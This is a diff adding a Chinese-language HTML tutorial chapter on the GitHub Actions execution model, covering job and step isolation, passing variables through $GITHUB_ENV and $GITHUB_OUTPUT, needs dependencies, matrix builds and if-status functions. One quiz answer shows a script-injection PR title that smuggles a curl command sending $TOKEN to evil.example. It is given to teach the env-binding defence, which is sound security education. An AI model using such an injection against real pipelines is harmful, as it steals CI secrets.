@@ -1,0 +1,211 @@
+<!-- ====================================================================
+     PART 02: 核心执行模型 · Workflow、Job、Step、Runner 隔离机制与 DAG 矩阵编排
+     ==================================================================== -->
+<div class="wb-sec-header" id="execution-model" style="background:var(--plop-mint);">
+  <span class="wb-sec-num">02</span>
+  <span class="wb-sec-title">核心执行模型：Workflow、Job、Step、Runner 隔离机制与 DAG 矩阵编排</span>
+  <span class="plop-tag periwinkle">WORKFLOW · JOB ISOLATION · GITHUB_OUTPUT · NEEDS DAG · MATRIX</span>
+</div>
+
+<div class="plop-callout tip" style="margin-bottom:18px;">
+  <strong><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-target"></use></svg> 学完本章你能做什么：</strong>分清同一个 Job 内的 Steps 与不同 Jobs 之间的文件与环境变量隔离边界，用 <code>$GITHUB_OUTPUT</code> 安全传递跨任务元数据，并用 <code>needs</code> 与 <code>strategy.matrix</code> 编排串并联测试流水线。
+</div>
+
+<!-- 02.1 · 四层执行层级与环境隔离边界 -->
+<div class="wb-card" id="em-hierarchy" style="background:var(--plop-paper); margin-bottom:20px;">
+  <div class="washi-tape"></div>
+  <div class="chapter-q-pill"><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-blocks"></use></svg> 02.1 · 四层模型与隔离机制：为什么前一个 Job 编译出的二进制在下一个 Job 里找不到了</div>
+  <h3><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-blocks"></use></svg> 02.1 搞懂 Runner 虚拟机隔离：同 Job 共享磁盘，跨 Job 默认各自独立</h3>
+
+  <p>
+    写流水线最容易踩的入门误区，就是以为整份 YAML 从头到尾都在同一台机器上顺序跑。实际上，现代 CI 平台均采用<strong>四层执行结构</strong>与<strong>DAG（Directed Acyclic Graph，有向无环图）</strong>调度：
+  </p>
+
+  <ul>
+    <li><strong>Workflow（工作流）</strong>：对应一个 <code>.yml</code> 文件，由特定事件（如 <code>push</code>、<code>pull_request</code>）触发的一次完整流水线实例。</li>
+    <li><strong>Runner（执行器）</strong>：真正干活的机器（云端按需创建用完即毁的临时虚拟机，或企业内网常驻容器/物理机）。</li>
+    <li><strong>Job（任务）</strong>：调度的基本并发单元。<strong>未设置依赖的 Job 可并行调度；在标准 GitHub 托管 Runner 上，每个 Job 通常获得全新的独立运行环境</strong>——这意味着 <code>Job A</code> 在本地磁盘编译出的 <code>dist/</code> 目录，在 <code>Job B</code> 的机器上根本不存在（需通过第 05 章的 Artifacts 或镜像仓库显式传递）。</li>
+    <li><strong>Step（步骤）</strong>：<strong>同一个 Job 内部</strong>按从上到下顺序执行的最小单元。同一个 Job 里的所有 Steps <strong>共享同一块工作区磁盘（<code>$GITHUB_WORKSPACE</code>）</strong>，但要注意每个 <code>run:</code> 步骤都是独立的子 Shell 进程，直接写 <code>export FOO=bar</code> 在下一步会失效，必须写入平台环境文件 <code>$GITHUB_ENV</code>。</li>
+  </ul>
+
+  <!-- Editorial SVG: Job Isolation vs Step Sharing DAG -->
+  <figure style="margin:14px 0;">
+    <div style="max-width:100%; overflow-x:auto; padding-bottom:4px;">
+      <svg viewBox="0 0 880 284" style="width:100%; min-width:820px; height:auto; display:block; background:#FFFDF7; border:2.4px solid var(--plop-ink); border-radius:14px;" role="img" aria-labelledby="cicd-dag-title cicd-dag-desc">
+        <title id="cicd-dag-title">Workflow 中并行 Job 虚拟机隔离与同 Job 内顺序 Step 共享磁盘架构图</title>
+        <desc id="cicd-dag-desc">触发事件同时扇出并行启动 lint 与 unit-test 两个独立虚拟机 Job；两者全部成功后通过 needs 扇入触发 build-push Job，该 Job 内部三个 Step 顺序执行并共享同一工作区目录，最终触发 deploy-staging Job。</desc>
+        <defs>
+          <marker id="cicd-dag-arr-muted" markerWidth="8" markerHeight="6" refX="7" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#4f5d75"/>
+          </marker>
+          <marker id="cicd-dag-arr-accent" markerWidth="8" markerHeight="6" refX="7" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#bf4520"/>
+          </marker>
+          <marker id="cicd-dag-arr-link" markerWidth="8" markerHeight="6" refX="7" refY="3" orient="auto">
+            <polygon points="0 0, 8 3, 0 6" fill="#2e5aa8"/>
+          </marker>
+        </defs>
+
+        <!-- Zone: Focal Job Container showing shared workspace across Steps -->
+        <rect x="424" y="28" width="228" height="196" rx="8" fill="rgba(191,69,32,0.06)" stroke="#bf4520" stroke-width="1.6"/>
+        <rect x="444" y="20" width="188" height="16" rx="2" fill="#FFFDF7"/>
+        <text x="538" y="32" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="11.5" font-weight="700" fill="#bf4520">Job: build · 同机共享目录</text>
+
+        <!-- Connectors (drawn BEFORE boxes; fanned attach points >=12px apart) -->
+        <path d="M 144,112 H 164 Q 172,112 172,104 V 72 Q 172,64 180,64 H 196" fill="none" stroke="#4f5d75" stroke-width="1.4" marker-end="url(#cicd-dag-arr-muted)"/>
+        <path d="M 144,140 H 164 Q 172,140 172,148 V 180 Q 172,188 180,188 H 196" fill="none" stroke="#4f5d75" stroke-width="1.4" marker-end="url(#cicd-dag-arr-muted)"/>
+
+        <path d="M 368,64 H 388 Q 396,64 396,72 V 100 Q 396,108 404,108 H 424" fill="none" stroke="#bf4520" stroke-width="1.6" marker-end="url(#cicd-dag-arr-accent)"/>
+        <path d="M 368,188 H 388 Q 396,188 396,180 V 152 Q 396,144 404,144 H 424" fill="none" stroke="#bf4520" stroke-width="1.6" marker-end="url(#cicd-dag-arr-accent)"/>
+
+        <line x1="538" y1="88" x2="538" y2="108" stroke="#bf4520" stroke-width="1.4" marker-end="url(#cicd-dag-arr-accent)"/>
+        <line x1="538" y1="148" x2="538" y2="168" stroke="#bf4520" stroke-width="1.4" marker-end="url(#cicd-dag-arr-accent)"/>
+
+        <line x1="652" y1="126" x2="704" y2="126" stroke="#2e5aa8" stroke-width="1.6" marker-end="url(#cicd-dag-arr-link)"/>
+
+        <!-- Node 1: Event Trigger -->
+        <rect x="20" y="88" width="124" height="76" rx="6" fill="#FFFFFF" stroke="#2d3142" stroke-width="1.4"/>
+        <text x="82" y="118" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="12.5" font-weight="700" fill="#2d3142">触发事件</text>
+        <text x="82" y="140" text-anchor="middle" font-family="'Geist Mono',ui-monospace,monospace" font-size="9" fill="#4f5d75">on: push / PR</text>
+
+        <!-- Node 2: Parallel Job A -->
+        <rect x="196" y="28" width="172" height="72" rx="6" fill="#FFFFFF" stroke="#2d3142" stroke-width="1.3"/>
+        <text x="282" y="54" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="12.5" font-weight="700" fill="#2d3142">Job: lint（并行）</text>
+        <text x="282" y="76" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="10.5" fill="#5a6580">Runner A · 独立空虚拟机</text>
+
+        <!-- Node 3: Parallel Job B -->
+        <rect x="196" y="152" width="172" height="72" rx="6" fill="#FFFFFF" stroke="#2d3142" stroke-width="1.3"/>
+        <text x="282" y="178" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="12.5" font-weight="700" fill="#2d3142">Job: unit-test（并行）</text>
+        <text x="282" y="200" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="10.5" fill="#5a6580">Runner B · 独立空虚拟机</text>
+
+        <!-- Steps inside Focal Job C -->
+        <rect x="444" y="48" width="188" height="40" rx="6" fill="#FFFFFF" stroke="#bf4520" stroke-width="1.2"/>
+        <text x="538" y="72" text-anchor="middle" font-family="'Geist Mono',ui-monospace,monospace" font-size="9.5" font-weight="600" fill="#2d3142">Step 1: checkout</text>
+
+        <rect x="444" y="108" width="188" height="40" rx="6" fill="#FFFFFF" stroke="#bf4520" stroke-width="1.2"/>
+        <text x="538" y="132" text-anchor="middle" font-family="'Geist Mono',ui-monospace,monospace" font-size="9.5" font-weight="600" fill="#2d3142">Step 2: docker build</text>
+
+        <rect x="444" y="168" width="188" height="40" rx="6" fill="#FFFFFF" stroke="#bf4520" stroke-width="1.2"/>
+        <text x="538" y="192" text-anchor="middle" font-family="'Geist Mono',ui-monospace,monospace" font-size="9.5" font-weight="600" fill="#2d3142">Step 3: push image</text>
+
+        <!-- Node 5: Downstream Deploy Job -->
+        <rect x="704" y="88" width="156" height="76" rx="6" fill="rgba(46,90,168,0.06)" stroke="#2e5aa8" stroke-width="1.5"/>
+        <text x="782" y="116" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="12.5" font-weight="700" fill="#2e5aa8">Job: deploy</text>
+        <text x="782" y="138" text-anchor="middle" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="10.5" fill="#4f5d75">Runner D · needs: build</text>
+
+        <!-- Bottom Legend Strip -->
+        <line x1="20" y1="240" x2="860" y2="240" stroke="rgba(45,49,66,0.14)" stroke-width="1"/>
+        <line x1="24" y1="262" x2="52" y2="262" stroke="#4f5d75" stroke-width="1.4"/>
+        <text x="60" y="266" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="11.5" fill="#4f5d75">默认并行分派到不同虚拟机（磁盘互不相通）</text>
+        <line x1="364" y1="262" x2="392" y2="262" stroke="#bf4520" stroke-width="1.6"/>
+        <text x="400" y="266" font-family="'Geist','Noto Sans SC','PingFang SC',sans-serif" font-size="11.5" fill="#4f5d75">needs 汇聚门禁与同 Job 内顺序 Step（共享磁盘）</text>
+      </svg>
+    </div>
+  </figure>
+
+  <div class="plop-code-box" style="margin-bottom:0;">
+    <div class="plop-code-head">
+      <span><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-code"></use></svg> 跨 Step 与跨 Job 安全传递变量（$GITHUB_ENV vs $GITHUB_OUTPUT）</span>
+      <button type="button" class="sticker-btn" style="padding:2px 9px; font-size:11px;" onclick="copyText('code-ci-outputs', this)">复制配置</button>
+    </div>
+    <pre class="plop-code-pre" id="code-ci-outputs"><code><span class="c-kw">defaults</span>:
+  <span class="c-kw">run</span>:
+    <span class="c-kw">shell</span>: bash
+
+<span class="c-kw">jobs</span>:
+  <span class="c-kw">prepare</span>:
+    <span class="c-kw">runs-on</span>: ubuntu-latest
+    <span class="c-cm"># 声明本 Job 对外暴露给下游 Job 读取的输出字典</span>
+    <span class="c-kw">outputs</span>:
+      <span class="c-kw">image_tag</span>: ${{ steps.meta.outputs.short_sha }}
+    <span class="c-kw">steps</span>:
+      - <span class="c-kw">id</span>: meta
+        <span class="c-kw">run</span>: |
+          <span class="c-cm"># 1. 写入 $GITHUB_ENV：仅对当前 Job 后续 Step 生效的环境变量</span>
+          echo "BUILD_TIME=$(date -u +%Y-%m-%dT%H:%M:%SZ)" &gt;&gt; "$GITHUB_ENV"
+          <span class="c-cm"># 2. 写入 $GITHUB_OUTPUT：挂载到当前 Step(id=meta)，可上升为 Job Output 传给其他 Job</span>
+          echo "short_sha=${GITHUB_SHA::7}" &gt;&gt; "$GITHUB_OUTPUT"
+
+  <span class="c-kw">deploy</span>:
+    <span class="c-kw">needs</span>: prepare
+    <span class="c-kw">runs-on</span>: ubuntu-latest
+    <span class="c-kw">steps</span>:
+      - <span class="c-kw">name</span>: Read upstream job output safely via env
+        <span class="c-cm"># 推荐通过 env: 承接表达式，避免把外部可控字符串直接拼进 run 脚本引发命令注入</span>
+        <span class="c-kw">env</span>:
+          <span class="c-kw">TARGET_TAG</span>: ${{ needs.prepare.outputs.image_tag }}
+        <span class="c-kw">run</span>: |
+          echo "Preparing source revision: $TARGET_TAG"</code></pre>
+  </div>
+</div>
+
+<!-- 02.2 · needs 串并联条件与 Matrix 矩阵测试 -->
+<div class="wb-card" id="em-dag" style="background:var(--plop-paper);">
+  <div class="washi-tape periwinkle"></div>
+  <div class="chapter-q-pill"><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-flow"></use></svg> 02.2 · 依赖控制与矩阵验证：needs 条件状态函数与 strategy.matrix 多环境展开</div>
+  <h3><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-flow"></use></svg> 02.2 用 <code>needs</code> 控制先后依赖，用 <code>matrix</code> 一次覆盖多版本与多系统</h3>
+
+  <p>
+    当我们需要同时在 Go 1.22 / 1.23 或 Ubuntu / macOS 下验证兼容性，不需要复制粘贴好几份重复的 Job，直接声明 <strong><code>strategy.matrix</code>（矩阵策略）</strong> 即可按笛卡尔积自动展开并行跑；而在收尾通知或清理步骤中，通过内置状态函数控制是否放行：
+  </p>
+
+  <div class="wb-grid-2" style="margin-bottom:16px;">
+    <div class="plop-code-box" style="margin-bottom:0;">
+      <div class="plop-code-head">
+        <span><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-blocks"></use></svg> matrix 多版本并行与 fail-fast 配置</span>
+        <button type="button" class="sticker-btn" style="padding:2px 9px; font-size:11px;" onclick="copyText('code-ci-matrix', this)">复制配置</button>
+      </div>
+      <pre class="plop-code-pre" id="code-ci-matrix"><code><span class="c-kw">defaults</span>:
+  <span class="c-kw">run</span>:
+    <span class="c-kw">shell</span>: bash
+
+<span class="c-kw">jobs</span>:
+  <span class="c-kw">compat-test</span>:
+    <span class="c-kw">strategy</span>:
+      <span class="c-cm"># 默认 fail-fast 为 true（任一组合报错立刻取消其余组合）；</span>
+      <span class="c-cm"># 设为 false 可一次性看全所有操作系统/版本的报错情况</span>
+      <span class="c-kw">fail-fast</span>: false
+      <span class="c-kw">matrix</span>:
+        <span class="c-kw">os</span>: [ubuntu-latest, macos-latest]
+        <span class="c-kw">node</span>: [<span class="c-str">"20"</span>, <span class="c-str">"22"</span>]
+        <span class="c-cm"># 共自动裂变为 2 × 2 = 4 个并行虚拟机任务</span>
+    <span class="c-kw">runs-on</span>: ${{ matrix.os }}
+    <span class="c-kw">steps</span>:
+      - <span class="c-kw">uses</span>: actions/checkout@v4
+      - <span class="c-kw">uses</span>: actions/setup-node@v4
+        <span class="c-kw">with</span>:
+          <span class="c-kw">node-version</span>: ${{ matrix.node }}
+      - <span class="c-kw">run</span>: npm ci &amp;&amp; npm test</code></pre>
+    </div>
+
+    <div style="background:#FFFDF7; border:2.2px solid var(--plop-ink); border-radius:12px; padding:12px 14px;">
+      <div style="font-weight:900; font-size:14px; color:var(--plop-ink); margin-bottom:8px;"><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-scale"></use></svg> 4 个高频条件执行状态函数（<code>if: ...</code>）</div>
+      <ul style="margin:0; padding-left:18px; font-size:12.8px; line-height:1.76; color:var(--plop-ink-text);">
+        <li><strong><code>success()</code>（默认行为）</strong>：仅当前置所有 Step 或 <code>needs</code> 上游 Job 全部成功时才执行。</li>
+        <li><strong><code>failure()</code></strong>：前置步骤或上游 Job 出现失败时触发，常用于<strong>发送飞书/企微报错通知</strong>或上传排障崩溃日志。</li>
+        <li><strong><code>always()</code></strong>：无论成功、失败还是被手动取消都会运行（常用于<strong>清理临时云端测试资源</strong>；通知或收尾若希望忽略失败但响应取消，可写 <code>if: ${{ !cancelled() }}</code>；部署还必须检查上游成功，不能仅凭该条件放行）。</li>
+        <li><strong>分支与事件收口</strong>：发布 Job 常额外加一道双保险 <code>if: github.event_name == 'push' &amp;&amp; github.ref == 'refs/heads/main'</code>，确保 PR 阶段绝不误触生产部署。</li>
+      </ul>
+    </div>
+  </div>
+
+  <h4 id="quiz-02" style="margin:0 0 8px;"><svg class="plop-ico" aria-hidden="true"><use href="#plop-ico-check"></use></svg> 本章即时场景题（先想答案，再点击展开）</h4>
+  <details class="plop-drawer">
+    <summary><span class="plop-drawer-title">1. 小陈在第一个 Step 写了 <code>run: export APP_VER=1.2.0</code>，紧接着在同一个 Job 的第二个 Step 写 <code>run: echo $APP_VER</code>，为什么打印出来是空的？</span></summary>
+    <div class="drawer-body">
+      <p>因为每个 <code>run:</code> Step 都会启动一个<strong>全新的独立子 Shell 进程</strong>，进程退出后内存里的 <code>export</code> 变量随之销毁。正确写法是写入环境文件：<code>echo "APP_VER=1.2.0" &gt;&gt; "$GITHUB_ENV"</code>，Runner 会在启动下一个 Step 前自动加载注入。</p>
+    </div>
+  </details>
+  <details class="plop-drawer">
+    <summary><span class="plop-drawer-title">2. 为什么在 <code>run:</code> 脚本里不建议直接写 <code>echo "${{ github.event.pull_request.title }}"</code>，而推荐先放进 <code>env: PR_TITLE: ${{ ... }}</code> 再在脚本里读 <code>"$PR_TITLE"</code>？</span></summary>
+    <div class="drawer-body">
+      <p><strong>防范表达式模板注入攻击（Script Injection）。</strong><code>${{ ... }}</code> 会在 Shell 解析前做纯文本替换；如果外部贡献者把 PR 标题起名为 <code>fix"; curl https://evil.example/steal?t=$TOKEN; echo "</code>，直接拼接会截断引号执行任意命令。先绑定为环境变量再用双引号 <code>"$PR_TITLE"</code> 读取，Shell 只会把它当作纯数据字符串处理。</p>
+    </div>
+  </details>
+  <details class="plop-drawer">
+    <summary><span class="plop-drawer-title">3. 给通知 Job 配置了 <code>needs: [build, deploy]</code> 和 <code>if: always()</code>，当同学手动点击「Cancel workflow」取消流水线时，通知 Job 还会跑吗？</span></summary>
+    <div class="drawer-body">
+      <p><strong>会照常运行。</strong><code>always()</code> 连手动取消（Cancelled）状态也会放行；如果希望“不论上游成功还是报错都发通知，但人为手动取消时安静退出”，条件应写为 <strong><code>if: ${{ !cancelled() }}</code></strong>。</p>
+    </div>
+  </details>
+</div>
